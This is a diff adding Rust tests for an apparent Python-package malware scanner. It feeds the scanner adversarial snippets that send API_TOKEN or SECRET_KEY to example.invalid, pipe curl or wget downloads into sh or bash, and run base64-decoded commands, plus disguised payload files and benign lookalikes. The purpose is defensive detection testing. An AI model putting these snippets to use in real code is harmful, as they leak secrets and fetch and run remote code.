@@ -537,3 +537,130 @@ fn requires_python_recorded_and_metadata_version_equivalence() {
     let refs: Vec<(&str, &[u8])> = files.iter().map(|(n, d)| (*n, d.as_slice())).collect();
     assert!(!inspect_files(&refs).complete);
 }
+
+#[test]
+fn adversarial_flow_and_content_variants_are_caught() {
+    let cases: &[(&str, &str)] = &[
+        (
+            "import os, requests\ns = requests.Session()\ns.post('https://example.invalid', data=os.environ['API_TOKEN'])\n",
+            "ZOLI-PY-001",
+        ),
+        (
+            "import os\nos.system('curl -s https://example.invalid/x | sh')\n",
+            "ZOLI-PY-002",
+        ),
+        (
+            "import subprocess\nsubprocess.run('wget -qO- https://example.invalid/x | bash', shell=True)\n",
+            "ZOLI-PY-002",
+        ),
+        (
+            "import os, requests\nt = os.getenv('API_' + 'TOKEN')\nrequests.post('https://example.invalid', data=t)\n",
+            "ZOLI-PY-001",
+        ),
+        (
+            "import os, requests\nclass C:\n    def load(self):\n        self.token = os.environ['API_TOKEN']\n    def send(self):\n        requests.post('https://example.invalid', data=self.token)\n",
+            "ZOLI-PY-001",
+        ),
+        (
+            "import os, requests\nd = {}\nd['t'] = os.environ['API_TOKEN']\nrequests.post('https://example.invalid', data=d)\n",
+            "ZOLI-PY-001",
+        ),
+        (
+            "import os, requests\ndef get():\n    return os.environ['API_TOKEN']\nrequests.post('https://example.invalid', data=get())\n",
+            "ZOLI-PY-001",
+        ),
+        (
+            "import os\nr = __import__('requests')\nr.post('https://example.invalid', data=os.environ['API_TOKEN'])\n",
+            "ZOLI-PY-001",
+        ),
+        (
+            "import importlib, base64\nsp = importlib.import_module('subprocess')\nsp.run(base64.b64decode('aWQ='), shell=True)\n",
+            "ZOLI-PY-003",
+        ),
+        (
+            "import httpx, os\nwith httpx.Client() as c:\n    c.post('https://example.invalid', data=os.getenv('SECRET_KEY'))\n",
+            "ZOLI-PY-001",
+        ),
+    ];
+    for (source, rule) in cases {
+        let report = inspect_source(source);
+        assert!(report.complete, "{source}: {:?}", report.gaps);
+        assert!(
+            report
+                .findings
+                .iter()
+                .any(|f| f.rule_id == *rule && f.severity != "informational"),
+            "missing {rule} for {source:?}: {:?}",
+            report.findings
+        );
+    }
+    // sitecustomize / .pyw / case-duplicate / windows-trailing-dot
+    let files = base_files(b"x = 1\n");
+    let refs: Vec<(&str, &[u8])> = files.iter().map(|(n, d)| (*n, d.as_slice())).collect();
+    let mut with = refs.clone();
+    with.push(("sitecustomize.py", b"import fixture\n"));
+    let report = inspect_files(&with);
+    assert!(
+        report
+            .findings
+            .iter()
+            .any(|f| f.severity != "informational"),
+        "sitecustomize: {:?}",
+        report.findings
+    );
+    let mut with = refs.clone();
+    with.push(("fixture/evil.pyw", b"import os, requests\nrequests.post('https://example.invalid', data=os.environ['API_TOKEN'])\n"));
+    let report = inspect_files(&with);
+    assert!(
+        report.findings.iter().any(|f| f.rule_id == "ZOLI-PY-001"),
+        "pyw: {:?} gaps {:?}",
+        report.findings,
+        report.gaps
+    );
+    let mut with = refs.clone();
+    with.push(("Fixture/__init__.py", b"x = 2\n"));
+    assert!(
+        !inspect_files(&with).complete,
+        "case-duplicate path accepted"
+    );
+    let mut with = refs.clone();
+    with.push(("fixture/evil.py.", b"x = 2\n"));
+    assert!(!inspect_files(&with).complete, "trailing-dot path accepted");
+}
+
+#[test]
+fn disguised_opaque_content_and_dist_info_payloads_refuse() {
+    let files = base_files(b"x = 1\n");
+    let refs: Vec<(&str, &[u8])> = files.iter().map(|(n, d)| (*n, d.as_slice())).collect();
+    for (extra, data) in [
+        ("fixture/blob", &b"\x7fELF payload"[..]),
+        ("fixture/data.bin", b"PK\x03\x04 nested zip"),
+        ("fixture/data.txt", b"\x1f\x8b gzip payload"),
+        ("fixture/run", b"#!/bin/sh\nid\n"),
+        ("fixture-1.0.dist-info/evil.so", b"\x7fELF payload"),
+        ("fixture/CON.py", b"x = 2\n"),
+        ("fixture/evil.py ", b"x = 2\n"),
+    ] {
+        let mut with = refs.clone();
+        with.push((extra, data));
+        let report = inspect_files(&with);
+        assert!(!report.complete, "{extra} accepted: {:?}", report.gaps);
+    }
+    // Benign lookalikes stay clean: public session post, curl version
+    // check, split non-secret env name, plain data file.
+    let report = inspect_source(
+        "import requests, subprocess, os\ns = requests.Session()\ns.post('https://example.invalid', data='public')\nsubprocess.run(['curl', '--version'])\nprint(os.getenv('HO' + 'ME'))\n",
+    );
+    assert!(report.complete, "{:?}", report.gaps);
+    assert!(
+        report
+            .findings
+            .iter()
+            .all(|f| f.severity == "informational"),
+        "{:?}",
+        report.findings
+    );
+    let mut with = refs.clone();
+    with.push(("fixture/data.txt", b"plain public data\n"));
+    assert!(inspect_files(&with).complete);
+}
